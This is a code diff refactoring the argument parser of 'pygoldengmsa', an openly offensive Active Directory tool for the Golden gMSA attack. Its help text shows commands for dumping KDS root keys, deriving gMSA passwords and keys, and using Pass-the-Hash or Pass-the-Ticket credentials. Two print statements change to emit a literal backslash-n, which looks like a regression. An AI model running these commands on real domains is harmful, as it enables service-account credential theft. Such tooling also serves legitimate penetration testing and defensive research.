@@ -522,8 +522,7 @@ def process_convert(args):
                 "convert a password blob to AES keys"
             )
             print(
-                "Example: pygoldengmsa -d domain.local -u svc_sql$ convert "
-                "-b <base64 password blob>"
+                "Example: pygoldengmsa convert -b <base64 password blob> -u svc_sql$ -d domain.local"
             )
             return
 
@@ -576,70 +575,18 @@ def process_wordlist(args):
             traceback.print_exc()
 
 
-def main():
-    """Main application entry point."""
-    setup_logging()
 
-    parser = argparse.ArgumentParser(
-        description="GoldenGMSA - Exploit Group Managed Service Accounts (gMSA) in Active Directory",
-        formatter_class=argparse.RawDescriptionHelpFormatter,
-        epilog="""
-Examples:
+def add_common_args(subparser):
+    """Add shared authentication and global flags to a subparser.
 
-# Enumerate all gMSA accounts
-pygoldengmsa gmsainfo
-
-# Query a specific gMSA by SID
-pygoldengmsa gmsainfo --sid S-1-5-21-2183999363-403723741-3725858571
-
-# Dump all KDS Root Keys
-pygoldengmsa kdsinfo
-
-# Dump a specific KDS Root Key
-pygoldengmsa kdsinfo --guid 46e5b8b9-ca57-01e6-e8b9-fbb267e4adeb
-
-# Compute gMSA password (online mode)
-pygoldengmsa compute --sid S-1-5-21-2183999363-403723741-3725858571
-
-# Compute gMSA password (offline mode)
-pygoldengmsa compute --sid S-1-5-21-2183999363-403723741-3725858571 \\
-    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
-    --pwdid AQAAAEtEU0sCAAAAaAEAABAAAAADAAAA...
-
-# Generate msds-ManagedPasswordID wordlist for a KDS root key
-pygoldengmsa wordlist -g f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0 \\
-    -d domain.local -f domain.local
-
-# Compute NT hashes for every wordlist candidate (offline)
-pygoldengmsa compute --sid S-1-5-21-2183999363-403723741-3725858571 \\
-    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
-    --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt
-
-# Compute Kerberos AES-256 keys for every wordlist candidate (offline)
-pygoldengmsa -d domain.local -u svc_sql$ compute --sid S-1-5-21-2183999363-403723741-3725858571 \\
-    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
-    --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt \\
-    --hash-type aes256
-
-# Compute AES-256 keys and identify the correct one against the KDC
-pygoldengmsa -d domain.local -u svc_sql$ --dc-ip 10.0.0.1 compute \\
-    --sid S-1-5-21-2183999363-403723741-3725858571 \\
-    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
-    --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt \\
-    --hash-type aes256 --verify
-
-# Convert a gMSA password blob to NTLM and Kerberos AES keys
-pygoldengmsa -d domain.local -u svc_sql$ convert \\
-    -b DNcfjC58...<base64 password blob>...
-        """,
-    )
-
-    parser.add_argument(
+    This allows the pattern: pygoldengmsa <command> [positional] [flags]
+    instead of requiring global flags before the command.
+    """
+    subparser.add_argument(
         "--verbose", "-v", action="store_true", help="Enable verbose debug output"
     )
 
-    # Global authentication arguments
-    auth_group = parser.add_argument_group("Authentication")
+    auth_group = subparser.add_argument_group("Authentication")
     auth_group.add_argument(
         "-u",
         "--username",
@@ -654,31 +601,88 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
         "--use-ssl", action="store_true", help="Use LDAPS (port 636)"
     )
 
-    # Advanced authentication (PTH/PTT)
-    advanced_auth_group = parser.add_argument_group("Advanced Authentication (PTH/PTT)")
-    advanced_auth_group.add_argument(
+    adv_group = subparser.add_argument_group("Advanced Authentication (PTH/PTT)")
+    adv_group.add_argument(
         "--nt-hash",
         "--nthash",
         type=str,
         help="NT hash for Pass-the-Hash (format: 32 hex chars)",
     )
-    advanced_auth_group.add_argument(
+    adv_group.add_argument(
         "--lm-hash",
         "--lmhash",
         type=str,
         help="LM hash for Pass-the-Hash (optional, default: empty)",
     )
-    advanced_auth_group.add_argument(
+    adv_group.add_argument(
         "--aes-key", "--aeskey", type=str, help="AES key for Kerberos authentication"
     )
-    advanced_auth_group.add_argument(
+    adv_group.add_argument(
         "--ccache", type=str, help="Kerberos ccache file for Pass-the-Ticket"
     )
-    advanced_auth_group.add_argument(
+    adv_group.add_argument(
         "--use-kerberos",
         "--kerberos",
         action="store_true",
         help="Force Kerberos authentication",
+    )
+
+
+def main():
+    """Main application entry point."""
+    setup_logging()
+
+    parser = argparse.ArgumentParser(
+        description="GoldenGMSA - Exploit Group Managed Service Accounts (gMSA) in Active Directory",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog="""
+Examples:
+
+# Enumerate all gMSA accounts
+pygoldengmsa gmsainfo -u user@domain.local -p Pass -d domain.local --dc-ip 10.0.0.1
+
+# Query a specific gMSA by SID
+pygoldengmsa gmsainfo S-1-5-21-2183999363-403723741-3725858571 -u user@domain.local -p Pass -d domain.local
+
+# Dump all KDS Root Keys
+pygoldengmsa kdsinfo -u user@domain.local -p Pass -d domain.local --dc-ip 10.0.0.1
+
+# Dump a specific KDS Root Key
+pygoldengmsa kdsinfo --guid 46e5b8b9-ca57-01e6-e8b9-fbb267e4adeb -u user@domain.local -p Pass -d domain.local
+
+# Compute gMSA password (online mode)
+pygoldengmsa compute S-1-5-21-2183999363-403723741-3725858571 -u user@domain.local -p Pass -d domain.local
+
+# Compute gMSA password (offline mode)
+pygoldengmsa compute S-1-5-21-2183999363-403723741-3725858571 \\
+    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
+    --pwdid AQAAAEtEU0sCAAAAaAEAABAAAAADAAAA...
+
+# Generate msds-ManagedPasswordID wordlist for a KDS root key
+pygoldengmsa wordlist -g f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0 \\
+    -d domain.local -f domain.local
+
+# Compute NT hashes for every wordlist candidate (offline)
+pygoldengmsa compute S-1-5-21-2183999363-403723741-3725858571 \\
+    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
+    --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt
+
+# Compute Kerberos AES-256 keys for every wordlist candidate (offline)
+pygoldengmsa compute S-1-5-21-2183999363-403723741-3725858571 \\
+    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
+    --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt \\
+    --hash-type aes256 -u svc_sql$ -d domain.local
+
+# Compute AES-256 keys and identify the correct one against the KDC
+pygoldengmsa compute S-1-5-21-2183999363-403723741-3725858571 \\
+    --kdskey AQAAALm45UZXyuYB6Ln7smfkresAAAA... \\
+    --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt \\
+    --hash-type aes256 --verify -u svc_sql$ -d domain.local --dc-ip 10.0.0.1
+
+# Convert a gMSA password blob to NTLM and Kerberos AES keys
+pygoldengmsa convert -b DNcfjC58...<base64 password blob>... \\
+    -u svc_sql$ -d domain.local
+        """,
     )
 
     subparsers = parser.add_subparsers(dest="command", help="Available commands")
@@ -687,18 +691,22 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
     gmsa_parser = subparsers.add_parser(
         "gmsainfo", help="Query gMSA account information"
     )
-    gmsa_parser.add_argument("-s", "--sid", type=str, help="SID of the gMSA to query")
+    gmsa_parser.add_argument(
+        "sid", nargs="?", type=str, help="SID of the gMSA to query (optional)"
+    )
+    add_common_args(gmsa_parser)
 
     # kdsinfo command
     kds_parser = subparsers.add_parser("kdsinfo", help="Query KDS Root Key information")
     kds_parser.add_argument(
         "-g", "--guid", type=str, help="GUID of the KDS Root Key object"
     )
+    add_common_args(kds_parser)
 
     # compute command
     compute_parser = subparsers.add_parser("compute", help="Compute gMSA passwords")
     compute_parser.add_argument(
-        "-s", "--sid", type=str, required=True, help="SID of the gMSA account"
+        "sid", type=str, help="SID of the gMSA account"
     )
     compute_parser.add_argument(
         "-k",
@@ -743,6 +751,7 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
         "against the KDC (--dc-ip) with Kerberos AS-REQ pre-authentication and "
         "report the winning candidate; requires --pwdid-file, -u and -d",
     )
+    add_common_args(compute_parser)
 
     # wordlist command
     wordlist_parser = subparsers.add_parser(
@@ -756,6 +765,7 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
         required=True,
         help="GUID of the KDS Root Key (rkl), e.g. f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0",
     )
+    add_common_args(wordlist_parser)
 
     # convert command
     convert_parser = subparsers.add_parser(
@@ -769,6 +779,7 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
         required=True,
         help="Base64-encoded gMSA password blob (as printed by the compute command)",
     )
+    add_common_args(convert_parser)
 
     # Parse arguments with case-insensitive command normalization
     raw_args = sys.argv[1:]
@@ -838,7 +849,7 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
             )
             ldap_conn.connect()
             LdapUtils.set_connection(ldap_conn)
-            print(f"Connected to domain {domain}\n")
+            print(f"Connected to domain {domain}\\n")
 
         if args.command == "gmsainfo":
             process_gmsa_info(args)
@@ -858,7 +869,7 @@ pygoldengmsa -d domain.local -u svc_sql$ convert \\
             ldap_conn.disconnect()
 
     except KeyboardInterrupt:
-        print("\nInterrupted by user")
+        print("\\nInterrupted by user")
         sys.exit(1)
     except Exception as ex:
         print(f"Fatal error: {ex}")
